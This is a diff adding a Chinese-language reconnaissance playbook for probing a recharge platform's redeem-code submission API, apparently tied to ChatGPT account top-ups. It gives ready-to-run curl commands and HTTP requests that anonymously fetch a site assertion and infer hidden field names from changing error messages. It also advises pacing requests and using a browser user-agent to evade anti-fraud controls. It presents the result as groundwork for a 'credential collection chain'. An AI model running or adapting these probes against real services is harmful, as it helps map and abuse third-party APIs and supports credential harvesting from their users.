@@ -1,0 +1,116 @@
+# 兑换码提交接口字段级校验 oracle（accountEmail 差分）
+
+## 适用场景 / 原理
+
+自研代充、多站点平台把兑换码提交换算放在统一 API 域，前端用 `X-Site-Host` + `X-Site-Assertion` 标识站点。该接口的服务端参数校验按固定顺序逐项推进，且**未知字段被静默忽略**。因此：
+
+- 传一个不存在的字段名 → 校验停在第一个必填门；
+- 传对字段名 → 校验前移到下一道门，错误文案改变。
+
+用「换字段名后错误文案是否前移」即可精确还原服务端入参契约。这是字段名 oracle，不是数据泄露。
+
+## 前置条件
+
+- 目标 API 域可达，零账号 / 零 Cookie / 零 Authorization。
+- 需要合法的 `X-Site-Host` 与 `X-Site-Assertion`：两者均可匿名取得，见步骤 0。
+- 桌面浏览器 UA；串行请求，间隔 ≥3s，避免风控。
+- 优先直连（`curl --noproxy '*'`）；代理改写响应会造成假阴性。
+
+## 复现步骤
+
+### 步骤 0：匿名取站点凭证
+
+```bash
+T=https://api.<平台域>
+SITE=<站点域>
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+
+curl -sS --noproxy '*' -A "$UA" "$T/api/content/site?host=$SITE" -o site.json
+python3 -c "import json;print(json.load(open('site.json'))['data']['siteAssertion'])"
+# 取回 siteAssertion（形如 base64url(payload).base64url(hmac)，TTL 约 600s）
+```
+
+### 步骤 1：基线 —— 错误字段名
+
+```http
+POST /api/redeem/submit HTTP/2
+Host: api.<平台域>
+Content-Type: application/json
+X-Site-Host: <站点域>
+X-Site-Assertion: <siteAssertion>
+Origin: https://<站点域>
+
+{"code":"TEST1234","email":"test@example.com"}
+```
+
+期望：
+
+```json
+HTTP 400
+{"success":false,"error":{"code":"INVALID_INPUT","message":"请输入有效的 ChatGPT 账号邮箱。"}}
+```
+
+`email` 不是接口字段名，被静默忽略；服务端进入第一个真实字段的校验。
+
+### 步骤 2：字段名差分 —— accountEmail
+
+```http
+POST /api/redeem/submit HTTP/2
+Host: api.<平台域>
+Content-Type: application/json
+X-Site-Host: <站点域>
+X-Site-Assertion: <siteAssertion>
+Origin: https://<站点域>
+
+{"code":"AAAABBBBCCCCDDDD","accountEmail":"probe.user@gmail.com"}
+```
+
+期望：
+
+```json
+HTTP 400
+{"success":false,"error":{"code":"INVALID_INPUT","message":"请填写 6 到 160 个字符的验证信息摘要。"}}
+```
+
+错误前移到第三个必填门 → 证明：
+
+1. `accountEmail` 是真实字段名；
+2. 还存在第三个字段「验证信息摘要」，长度 6~160。
+
+### 步骤 3：负控（必须做）
+
+把字段名换回 `chatgptEmail` / `userEmail` / `email`，其他保持不变 → 均应退回步骤 1 的邮箱错误。若某个变体也前移，说明服务端做了多字段别名兼容，需重新取契约，不能直接下结论。
+
+### 步骤 4：回显面检查（确认不泄露提交内容）
+
+同请求追加 `tokenContent`（内含哨兵 `tok_PROBE_12345`）与 `allowOverwrite:false`：
+
+```json
+{"code":"AAAABBBBCCCCDDDD","accountEmail":"probe.user@gmail.com","tokenContent":"{\"user\":{\"email\":\"probe.user@gmail.com\"},\"accessToken\":\"tok_PROBE_12345\"}","allowOverwrite":false}
+```
+
+期望：响应仍只有 `code` / `message`，body 中不出现 `tok_PROBE_12345` 或 `probe.user@gmail.com`。
+
+## 判据
+
+- HTTP 400 的业务文案随字段名改变而前移/后退；
+- 假字段名被静默忽略，不返回 `unknown field`；
+- 错误体只含 `code` / `message`，无提交内容回显。
+
+三条同时成立即命中。
+
+## 常见失败原因
+
+| 现象 | 原因 / 处理 |
+|---|---|
+| 401/403 | `X-Site-Host` / `X-Site-Assertion` 缺失、过期或与站点不匹配；重新走步骤 0 取 |
+| 422 或缺字段提示 | 请求路径/版本不同，或该部署已改校验顺序；以当前错误文案为准重建 |
+| 所有字段名都返回同一错误 | 字段名校验被合并成统一提示，oracle 不成立 |
+| 走代理后 502/HTML | 代理改写；改 `--noproxy '*'` 直连复测 |
+| 响应回显了提交的 token | 不是本条；升级为凭据回显类问题单独记录 |
+
+## 影响边界
+
+- 只泄露**入参契约与校验顺序**，不泄露 token、session、账号信息。
+- 价值：为后续兑换码/凭据收集链路的精确构造提供字段名与长度约束。
+- 不能单独当作数据泄露或后台权限，定级 low。
